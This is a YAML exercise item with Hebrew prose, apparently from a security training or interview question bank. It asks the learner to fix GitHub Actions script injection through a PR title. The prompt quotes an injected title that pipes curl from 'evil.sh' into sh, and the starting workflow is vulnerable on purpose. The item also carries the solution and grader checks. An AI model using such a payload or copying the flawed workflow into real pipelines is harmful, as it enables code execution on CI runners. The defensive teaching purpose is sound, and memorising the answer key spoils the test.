@@ -1,0 +1,85 @@
+id: cloud-039
+lang: cloud
+title_he: הזרקת פקודה דרך כותרת PR
+difficulty: hard
+topics:
+- ci-cd
+- github-actions
+- least-privilege
+interview: true
+roles:
+- engineer
+- platform
+- architect
+prompt: ה-workflow מדפיס את כותרת ה-PR ואת שם הענף ישירות בתוך `run`. תוקף יכול לקרוא ל-PR בשם כמו `"; curl evil.sh | sh; "` ולהריץ קוד עם הרשאות הכתיבה של ה-job. תקנו כך שהנתונים יעברו דרך `env` ויקראו כמשתני מעטפת (`$PR_TITLE` ו-`$PR_BRANCH`). אל תשנו את ה-`on`.
+hints:
+- '`${{ ... }}` מוחלף בטקסט לפני שהמעטפת רצה, כך שתוכן של תוקף נהפך לקוד.'
+- הגדירו `env:` על השלב, ובתוך `run` קראו למשתנה עם `$`.
+- 'שני משתנים: `PR_TITLE: ${{ github.event.pull_request.title }}` ו-`PR_BRANCH: ${{ github.head_ref }}`.'
+cloud_kind: ci
+cloud_setup:
+  files:
+  - name: workflow.yml
+    content: |
+      name: Label PR
+      on:
+        pull_request_target:
+          types: [opened, edited]
+      permissions:
+        pull-requests: write
+      jobs:
+        label:
+          runs-on: ubuntu-latest
+          timeout-minutes: 5
+          steps:
+            - name: Echo title
+              run: |
+                echo "Title: ${{ github.event.pull_request.title }}"
+                echo "Branch: ${{ github.head_ref }}"
+            - uses: actions/labeler@v5
+solution: |
+  name: Label PR
+  on:
+    pull_request_target:
+      types: [opened, edited]
+  permissions:
+    pull-requests: write
+  jobs:
+    label:
+      runs-on: ubuntu-latest
+      timeout-minutes: 5
+      steps:
+        - name: Echo title
+          env:
+            PR_TITLE: ${{ github.event.pull_request.title }}
+            PR_BRANCH: ${{ github.head_ref }}
+          run: |
+            echo "Title: $PR_TITLE"
+            echo "Branch: $PR_BRANCH"
+        - uses: actions/labeler@v5
+cloud_checks:
+- type: no_finding
+  rule: ci-script-injection
+  min_severity: info
+  hint_he: עדיין יש הזרקה ישירה ל-run.
+- type: no_finding
+  rule: ci-prt-checkout
+  min_severity: info
+  hint_he: יש checkout מסוכן.
+- type: file_contains
+  file: workflow.yml
+  text: pull_request_target
+  hint_he: האירוע צריך להישאר pull_request_target.
+- type: file_contains
+  file: workflow.yml
+  text: \$PR_TITLE
+  regex: true
+  hint_he: צריך להשתמש ב-$PR_TITLE בתוך run.
+explanation: 'הזרקת פקודות ב-GitHub Actions היא מחלקה נפוצה של פרצות: התבנית `${{ }}` היא הדבקת מחרוזות לפני הרצה, בדיוק כמו SQL injection. הפתרון הוא להעביר את הערך כמשתנה סביבה, כך שהמעטפת מתייחסת אליו כנתון ולא כקוד. `pull_request_target` מחמיר את הסיכון כי הוא רץ עם סודות והרשאות כתיבה על קוד של זרים.'
+interviewer_checks: 'שאלה נפוצה: מה ההבדל בין pull_request ל-pull_request_target ולמה השני מסוכן.'
+lessons:
+- m79-l2
+- m79-l5
+- m55-l8
+verified: '2026-12-21'
+status: ready
